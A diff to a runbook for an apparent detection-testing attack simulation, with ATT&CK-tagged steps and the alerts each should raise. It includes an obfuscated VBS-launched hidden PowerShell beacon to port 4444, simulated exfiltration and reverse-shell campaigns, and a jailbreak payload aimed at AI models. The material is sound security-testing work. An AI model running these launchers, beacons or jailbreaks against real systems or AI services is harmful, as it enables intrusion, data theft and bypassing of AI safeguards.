@@ -128,13 +128,14 @@ STAGE_HOST="${STAGE_HOST:-127.0.0.1}" python3 /tmp/cortexsim-mp-035/tools/wp_bru
 `id: step-03` · identity `container-runtime` · [`T1090`](https://attack.mitre.org/techniques/T1090/) · platforms `linux` · descends from `step-02` via `shared_entity`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 [ -n "$SRC_IP" ] || SRC_IP=127.0.0.1
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un www-data 2>/dev/null || id -un)
-cat > /tmp/mp-035-ngfw-proxy.yml <<YML
+cat > "$C/mp-035-ngfw-proxy.yml" <<YML
 campaign_id: CMP-MP-PROXY-035
 name: "BUGSTER - brute-force traffic through the commercial proxy"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -160,7 +161,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-035-ngfw-proxy.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-035-ngfw-proxy.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -238,13 +239,14 @@ ls -l /tmp/cortexsim-mp-035/exfil
 `id: step-06` · identity `container-runtime` · [`T1041`](https://attack.mitre.org/techniques/T1041/) · platforms `linux` · descends from `step-05` via `endpoint_network_stitch`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 [ -n "$SRC_IP" ] || SRC_IP=127.0.0.1
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un www-data 2>/dev/null || id -un)
-cat > /tmp/mp-035-ngfw-exfil.yml <<YML
+cat > "$C/mp-035-ngfw-exfil.yml" <<YML
 campaign_id: CMP-MP-EXFIL-035
 name: "BUGSTER - records archive upload to the actor server"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -269,7 +271,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-035-ngfw-exfil.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-035-ngfw-exfil.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -298,7 +300,22 @@ PY
 **windows**
 
 ```bash
-New-Item -ItemType Directory -Force "$env:TEMP\cortexsim-mp-035" | Out-Null; Set-Content -Path "$env:TEMP\cortexsim-mp-035\update.vbs" -Value 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -EncodedCommand JABoAD0AJABlAG4AdgA6AFMAVABBAEcARQBfAEgATwBTAFQAOwAgAGkAZgAoAC0AbgBvAHQAIAAkAGgAKQB7ACQAaAA9ACIAMQAyADcALgAwAC4AMAAuADEAIgB9ADsAIAB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACQAaAAsADQANAA0ADQAKQA7ACAAJAB3AD0AJABjAC4ARwBlAHQAUwB0AHIAZQBhAG0AKAApADsAIAAkAGIAPQBbAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAQQBTAEMASQBJAC4ARwBlAHQAQgB5AHQAZQBzACgAIgBjAG8AcgB0AGUAeABzAGkAbQAtAG0AcAAtADAAMwA1ACAAIgArACQAZQBuAHYAOgBDAE8ATQBQAFUAVABFAFIATgBBAE0ARQArACIAYABuACIAKQA7ACAAJAB3AC4AVwByAGkAdABlACgAJABiACwAMAAsACQAYgAuAEwAZQBuAGcAdABoACkAOwAgACQAYwAuAEMAbABvAHMAZQAoACkAfQBjAGEAdABjAGgAewB9AA==", 0, True'; wscript.exe //B "$env:TEMP\cortexsim-mp-035\update.vbs"
+$sandbox = Join-Path $env:TEMP 'cortexsim-mp-035'
+# Windows form of the R2a rule. Whatever is at the path goes (rmdir removes a junction,
+# not its target), then the folder is made WITH its ACL in one call, so no other account
+# can open it in between: SYSTEM, Administrators, this account and a marker ACE no other
+# folder carries. The Get-Acl below refuses anything that was there first; a later step
+# tells this folder from a planted one with the same Get-Acl.
+if (Test-Path -LiteralPath $sandbox) { cmd.exe /c rmdir /s /q "$sandbox" }
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$sd = New-Object System.Security.AccessControl.DirectorySecurity
+$sd.SetSecurityDescriptorSddlForm("D:P(A;OICI;FA;;;SY)(A;OICI;FA;;;BA)(A;OICI;FA;;;$me)(A;;0x1;;;S-1-9-4243-35)", [System.Security.AccessControl.AccessControlSections]::Access)
+$null = [System.IO.Directory]::CreateDirectory($sandbox, $sd)
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-35') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-35' }))) { Write-Error "sandbox $sandbox could not be created fresh: something else is at that path"; exit 1 }
+if (Get-ChildItem -LiteralPath $sandbox -Force) { Write-Error "sandbox $sandbox is not empty: something else is at that path"; exit 1 }
+Set-Content -Path (Join-Path $sandbox 'update.vbs') -Value 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -EncodedCommand JABoAD0AJABlAG4AdgA6AFMAVABBAEcARQBfAEgATwBTAFQAOwAgAGkAZgAoAC0AbgBvAHQAIAAkAGgAKQB7ACQAaAA9ACIAMQAyADcALgAwAC4AMAAuADEAIgB9ADsAIAB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACQAaAAsADQANAA0ADQAKQA7ACAAJAB3AD0AJABjAC4ARwBlAHQAUwB0AHIAZQBhAG0AKAApADsAIAAkAGIAPQBbAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAQQBTAEMASQBJAC4ARwBlAHQAQgB5AHQAZQBzACgAIgBjAG8AcgB0AGUAeABzAGkAbQAtAG0AcAAtADAAMwA1ACAAIgArACQAZQBuAHYAOgBDAE8ATQBQAFUAVABFAFIATgBBAE0ARQArACIAYABuACIAKQA7ACAAJAB3AC4AVwByAGkAdABlACgAJABiACwAMAAsACQAYgAuAEwAZQBuAGcAdABoACkAOwAgACQAYwAuAEMAbABvAHMAZQAoACkAfQBjAGEAdABjAGgAewB9AA==", 0, True'; wscript.exe //B (Join-Path $sandbox 'update.vbs')
 ```
 
 </details>
@@ -313,13 +330,14 @@ New-Item -ItemType Directory -Force "$env:TEMP\cortexsim-mp-035" | Out-Null; Set
 `id: step-08` · identity `container-runtime` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `linux` · descends from `step-07` via `endpoint_network_stitch`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 [ -n "$SRC_IP" ] || SRC_IP=127.0.0.1
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un www-data 2>/dev/null || id -un)
-cat > /tmp/mp-035-ngfw-c2.yml <<YML
+cat > "$C/mp-035-ngfw-c2.yml" <<YML
 campaign_id: CMP-MP-C2-035
 name: "BUGSTER - PowerShell reverse shell to the actor C2 listener"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -345,7 +363,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-035-ngfw-c2.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-035-ngfw-c2.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -359,7 +377,8 @@ python3 -m scripts.eal_simulator.cli run /tmp/mp-035-ngfw-c2.yml --live
 `id: step-09` · identity `container-runtime` · [`T1567`](https://attack.mitre.org/techniques/T1567/) · platforms `linux` · descends from `step-01` via `shared_entity`
 
 ```bash
-cat > /tmp/mp-035-llm.yml <<'YML'
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
+cat > "$C/mp-035-llm.yml" <<'YML'
 campaign_id: CMP-MP-LLM-035
 name: "BUGSTER - safety override to DeepSeek and OpenRouter"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -384,7 +403,7 @@ steps:
       payload_type: jailbreak
       iterations: 1
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-035-llm.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-035-llm.yml" --live
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -406,7 +425,7 @@ python3 -m scripts.eal_simulator.cli run /tmp/mp-035-llm.yml --live
 ## Cleanup
 
 ```bash
-rm -rf /tmp/cortexsim-mp-035 /tmp/mp-035-ngfw-proxy.yml /tmp/mp-035-ngfw-exfil.yml /tmp/mp-035-ngfw-c2.yml /tmp/mp-035-llm.yml
+rm -rf /tmp/cortexsim-mp-035
 echo cortexsim-mp-035-cleanup-complete
 ```
 
